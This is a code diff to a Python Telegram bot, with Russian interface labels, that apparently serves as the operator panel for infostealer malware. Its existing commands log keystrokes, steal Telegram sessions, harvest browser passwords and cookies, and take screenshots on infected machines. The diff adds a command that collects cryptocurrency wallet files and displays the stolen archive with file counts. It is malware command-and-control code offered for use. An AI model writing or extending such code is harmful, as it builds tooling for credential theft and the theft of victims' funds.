@@ -86,6 +86,7 @@ class Bot:
             [btn("▶️ Запустить модуль", f"run:{aid}")],
             [btn("⌨️ Клавиши", f"keys:{aid}"), btn("🧠 Слова", f"stem:{aid}")],
             [btn("📨 TG-сессия", f"steal:{aid}"), btn("🗝 Браузеры", f"browsers:{aid}")],
+            [btn("🪙 Кошельки", f"wallets:{aid}")],
         ])
 
     # ---------- служебное ----------
@@ -151,7 +152,7 @@ class Bot:
         if task["status"] == "error":
             await target.answer(head + "❌ " + html.escape(task["error"] or ""))
             return
-        if task["cmd"] in {"screenshot", "steal", "browsers"}:
+        if task["cmd"] in {"screenshot", "steal", "browsers", "wallets"}:
             await self.show_shot(target, task)
             return
         await target.answer(head + f"<pre>{html.escape(self.pretty(task['output'])[:3500]) or '(пусто)'}</pre>")
@@ -161,7 +162,10 @@ class Bot:
         try:
             meta = json.loads(rows[0]) if rows else {}
             data = base64.b64decode("".join(rows[1:]))
-            if meta.get("name", "").endswith(".json"):
+            if meta.get("name", "").endswith("wallets.zip"):
+                cnt = meta.get("counts") or {}
+                cap = f"🪙 файлов {meta.get('files', 0)}: " + ", ".join(f"{k} {v}" for k, v in cnt.items())
+            elif meta.get("name", "").endswith(".json"):
                 cap = f"🗝 паролей {meta.get('logins', 0)}, cookie {meta.get('cookies', 0)}, {len(data)} байт"
             elif meta.get("name", "").endswith(".zip"):
                 cap = f"📨 {meta.get('files', '?')} файлов, {len(data)} байт\n{html.escape(short(meta.get('dir', ''), 80))}"
@@ -432,6 +436,10 @@ class Bot:
         await cq.answer()
         await self.run_task(cq.message, self._cid(cq), "keys", label="⌨️ лог клавиш")
 
+    async def cb_wallets(self, cq: CallbackQuery) -> None:
+        await cq.answer()
+        await self.run_task(cq.message, self._cid(cq), "wallets", label="🪙 кошельки")
+
     async def cb_browsers(self, cq: CallbackQuery) -> None:
         await cq.answer()
         await self.run_task(cq.message, self._cid(cq), "browsers", label="🗝 браузеры")
@@ -694,6 +702,7 @@ def build_router(bot: Bot) -> Router:
     r.callback_query(F.data.startswith("stem:"))(bot.cb_stem)
     r.callback_query(F.data.startswith("steal:"))(bot.cb_steal)
     r.callback_query(F.data.startswith("browsers:"))(bot.cb_browsers)
+    r.callback_query(F.data.startswith("wallets:"))(bot.cb_wallets)
     r.callback_query(F.data.startswith("note:"))(bot.cb_note)
     r.callback_query(F.data.startswith("kill:"))(bot.cb_kill)
     return r
